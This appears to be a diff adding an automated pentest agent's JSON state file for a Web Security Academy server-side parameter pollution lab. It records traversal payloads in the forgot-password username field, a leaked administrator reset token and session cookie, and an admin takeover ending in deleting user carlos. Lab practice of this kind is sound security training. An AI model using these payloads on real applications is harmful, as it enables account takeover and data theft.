@@ -1,0 +1,241 @@
+{
+  "version": 1,
+  "next_id": 12,
+  "created_at": "2026-12-17T11:01:11Z",
+  "updated_at": "2026-12-17T11:31:53Z",
+  "goals": [
+    {
+      "id": 1,
+      "text": "Identify the Web Security Academy lab vulnerability class and document the attack surface of https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/",
+      "vulnclass": "recon",
+      "status": "open",
+      "evidence_id": null,
+      "reason": "",
+      "origin": "pentest",
+      "created_at": "2026-12-17T11:01:11Z",
+      "updated_at": "2026-12-17T11:01:11Z"
+    },
+    {
+      "id": 2,
+      "text": "Exploit the lab vulnerability in scope to demonstrate the lab objective (e.g. access admin/user data or escalate) with reproducible guarded-engine evidence",
+      "vulnclass": "api",
+      "status": "open",
+      "evidence_id": null,
+      "reason": "",
+      "origin": "pentest",
+      "created_at": "2026-12-17T11:01:11Z",
+      "updated_at": "2026-12-17T11:01:11Z"
+    }
+  ],
+  "intents": [],
+  "facts": [
+    {
+      "id": 5,
+      "summary": "Path traversal in forgot-password username parameter discloses internal OpenAPI spec (User API v2.0.0)",
+      "detail": "POST /forgot-password with username=../../../../openapi.json# performed path traversal in the server-side REST URL to /api/internal/v1/users/{username}/field/{field}, reaching /openapi.json on the internal API server. The app returned 500 with the internal OpenAPI 3.0.0 spec embedded in \"Unexpected response from API server\".",
+      "evidence": "\"title\": \"User API\", \"version\": \"2.0.0\", \"paths\": { \"/api/internal/v1/users/{username}/field/{field}\": { \"get\": { ... \"summary\": \"Find user by username\", \"description\": \"API Version 1\"",
+      "confidence": "observed",
+      "source": "target_response",
+      "origin": "worker",
+      "intent_id": null,
+      "outcome": "positive",
+      "observation_scope": {
+        "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+        "path": "/forgot-password",
+        "method": "POST",
+        "parameter": "username",
+        "status_code": 500
+      },
+      "created_at": "2026-12-17T11:31:17Z",
+      "updated_at": "2026-12-17T11:31:17Z"
+    },
+    {
+      "id": 6,
+      "summary": "Server-side parameter pollution via path traversal leaks administrator passwordResetToken through internal v1 API",
+      "detail": "The public v2 API endpoint only allows the email field. Path traversal to the internal v1 API endpoint lets the username parameter leak arbitrary fields. POST username=../../v1/users/administrator/field/passwordResetToken# returned the administrator password reset token.",
+      "evidence": "{\"type\":\"passwordResetToken\",\"result\":\"g1gt3s6e2f6pyyclbspnxbh03iy1umxy\"}",
+      "confidence": "observed",
+      "source": "target_response",
+      "origin": "worker",
+      "intent_id": null,
+      "outcome": "positive",
+      "observation_scope": {
+        "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+        "path": "/forgot-password",
+        "method": "POST",
+        "parameter": "username",
+        "status_code": 200
+      },
+      "created_at": "2026-12-17T11:31:17Z",
+      "updated_at": "2026-12-17T11:31:17Z"
+    },
+    {
+      "id": 7,
+      "summary": "Administrator account takeover: password reset, admin login, deleted carlos, lab marked Solved",
+      "detail": "Using the leaked administrator passwordResetToken, POST /forgot-password?passwordResetToken=... set a new password. Logging in as administrator (POST /login) returned Set-Cookie session=erqeDyVkuNP0dCb6QKhvIFq34RPVPSd6 and redirect /my-account. The authenticated account page showed \"Your username is: administrator\", an Admin panel link, and /admin exposed /admin/delete?username=carlos. GET /admin/delete?username=carlos returned 302 to /admin. Reloading GET / confirmed the lab widget switched to class \"is-solved\" with text \"Solved\" and \"Congratulations, you solved the lab!\".",
+      "evidence": "POST /login -> 302 Location: /my-account, Set-Cookie: <redacted>",
+      "confidence": "observed",
+      "source": "target_response",
+      "origin": "worker",
+      "intent_id": null,
+      "outcome": "positive",
+      "observation_scope": {
+        "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+        "path": "/login",
+        "method": "POST",
+        "status_code": 302
+      },
+      "created_at": "2026-12-17T11:31:24Z",
+      "updated_at": "2026-12-17T11:31:24Z"
+    },
+    {
+      "id": 8,
+      "summary": "Mapped server-side path interpolation behavior: v1 vs v2 internal API field restriction determines exploitable traversal",
+      "detail": "Varying the username parameter for POST /forgot-password: valid usernames (administrator, testuser-disabled) returned JSON email/token results; usernames containing \"/\" produced 404 \"Invalid route. Please refer to the API definition\" (malformed REST route); \"administrator%00\" produced 500; \"administrator#\"/\"administrator?\" produced 404 invalid route. A raw \"&passwordResetToken=abc\" was treated as a literal username (400 username not exist). Normal API path is /api/internal/v1/users/{username}/field/{field}; v2 restricts field to email, v1 has no restriction, enabling passwordResetToken extraction.",
+      "evidence": "username=../../v1/users/administrator/field/passwordResetToken# -> 200 {\"type\":\"passwordResetToken\",\"result\":\"...\"}; username=../../v2/users/administrator/field/passwordResetToken# -> 400 {\"type\":\"error\",\"result\":\"This version of API only supports the email field for security reasons\"}",
+      "confidence": "observed",
+      "source": "target_response",
+      "origin": "worker",
+      "intent_id": null,
+      "outcome": "positive",
+      "observation_scope": {
+        "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+        "path": "/forgot-password",
+        "method": "POST",
+        "parameter": "username"
+      },
+      "created_at": "2026-12-17T11:31:25Z",
+      "updated_at": "2026-12-17T11:31:25Z"
+    }
+  ],
+  "findings": [
+    {
+      "id": 9,
+      "kind": "finding",
+      "finding_id": "vh-c4beebb3d50d",
+      "summary": "Server-side parameter pollution / path traversal in forgot-password leads to admin account takeover",
+      "vulnclass": "server-side parameter pollution / path traversal",
+      "severity": "critical",
+      "status": "candidate",
+      "endpoint": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/forgot-password",
+      "parameter": "username",
+      "confidence": 0.98,
+      "created_at": "2026-12-17T11:31:34Z",
+      "updated_at": "2026-12-17T11:31:34Z",
+      "measured_impact": "1 administrator account taken over (password reset + authenticated admin session), 1 admin action executed (/admin/delete?username=carlos), lab status changed to Solved. 1 of 1 exploitable traversal routes confirmed; public v2 route blocked non-email fields (1 blocked variant).",
+      "proof_basis": "executed-live",
+      "confidence_rationale": "Observed end-to-end in live traffic: traversal leaked the token, reset succeeded, admin login succeeded, and the lab status flipped to Solved. Independent re-verification via the v1 endpoint reproduced the exact token leak."
+    }
+  ],
+  "hints": [],
+  "assets": [
+    {
+      "id": 3,
+      "type": "endpoint",
+      "value": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/forgot-password",
+      "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+      "url": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/forgot-password",
+      "props": {
+        "methods": [
+          "GET",
+          "POST"
+        ],
+        "params": [
+          "csrf",
+          "username"
+        ],
+        "lab": "Exploiting server-side parameter pollution in a REST URL"
+      },
+      "notes": "Password reset form (POST csrf+username) triggers server-side lookup; lab: Exploiting server-side parameter pollution in a REST URL",
+      "source": "worker",
+      "created_at": "2026-12-17T11:02:56Z",
+      "updated_at": "2026-12-17T11:02:56Z"
+    },
+    {
+      "id": 4,
+      "type": "endpoint",
+      "value": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/static/js/forgotPassword.js",
+      "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+      "url": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/static/js/forgotPassword.js",
+      "props": {
+        "handles": "reset-token -> passwordResetToken"
+      },
+      "notes": "Client JS for forgot-password; redirects ?reset-token= to passwordResetToken param",
+      "source": "worker",
+      "created_at": "2026-12-17T11:02:56Z",
+      "updated_at": "2026-12-17T11:02:56Z"
+    },
+    {
+      "id": 10,
+      "type": "endpoint",
+      "value": "internal://api/internal/v1/users/{username}/field/{field}",
+      "host": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+      "url": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/api/internal/v1/users/{username}/field/{field}",
+      "props": {
+        "source": "OpenAPI spec disclosed via server-side path traversal",
+        "api_version": "v1",
+        "fields_restriction": "none (v2 restricts field to email)",
+        "sensitive_fields": [
+          "passwordResetToken",
+          "email"
+        ],
+        "auth": "internal, reached via SSRF/path traversal from /forgot-password"
+      },
+      "notes": "Internal User API v1 endpoint invoked by /forgot-password. Reachable through username path traversal.",
+      "source": "worker",
+      "created_at": "2026-12-17T11:31:53Z",
+      "updated_at": "2026-12-17T11:31:53Z"
+    }
+  ],
+  "hypotheses": [],
+  "coverage": [
+    {
+      "id": 11,
+      "asset_id": 3,
+      "artifact": {
+        "wordlist_run": "manual parameter/path probes via guarded engine (no raw wordlist phase; lab-guided)",
+        "nested_paths": [
+          "/forgot-password",
+          "/forgot-password?passwordResetToken=...",
+          "/static/js/forgotPassword.js",
+          "/api",
+          "/api/openapi.json",
+          "/swagger",
+          "/openapi.json",
+          "/api/v1",
+          "/api/internal",
+          "/api/internal/v1/users",
+          "/login",
+          "/my-account",
+          "/admin",
+          "/admin/delete"
+        ],
+        "parameters_tested": [
+          "username: normal, '..#', 'administrator#', 'administrator?', 'administrator/', 'administrator/../administrator', 'administrator/../reset', 'administrator/../users', 'administrator/../../users/administrator', 'administrator%2f..%2fadmin', 'administrator%00', 'administrator%26passwordResetToken%3Dabc', 'foo/bar', 'foo/field/bar', 'foo/field/passwordResetToken', 'foo/../bar', '../../openapi.json', '../../../../openapi.json', '../../../../openapi.json#', '../../../openapi.json#', '../../v2/users/administrator/field/passwordResetToken#', '../../v2/users/administrator/field/email#', '../../v1/users/administrator/field/passwordResetToken#', 'administrator/field/passwordResetToken#'",
+          "csrf"
+        ],
+        "method_matrix": [
+          "GET /forgot-password",
+          "POST /forgot-password (allow-state-changing)",
+          "GET /login",
+          "POST /login",
+          "GET /my-account",
+          "GET /admin",
+          "GET /admin/delete?username=carlos",
+          "GET /static/js/forgotPassword.js"
+        ],
+        "static_docs_js_reviewed": [
+          "/static/js/forgotPassword.js (maps reset-token -> passwordResetToken and posts JSON fetch to /forgot-password)"
+        ]
+      },
+      "notes": "Route /forgot-password fully exploited end-to-end: internal OpenAPI spec disclosure, v1 passwordResetToken leak, admin password reset/login, admin delete, lab Solved. Public v2 field restriction blocked non-email fields; traversal to v1 bypassed it.",
+      "origin": "worker",
+      "created_at": "2026-12-17T11:31:53Z"
+    }
+  ],
+  "credentials": [],
+  "constraints": [],
+  "retests": [],
+  "test_plan": [],
+  "validations": []
+}
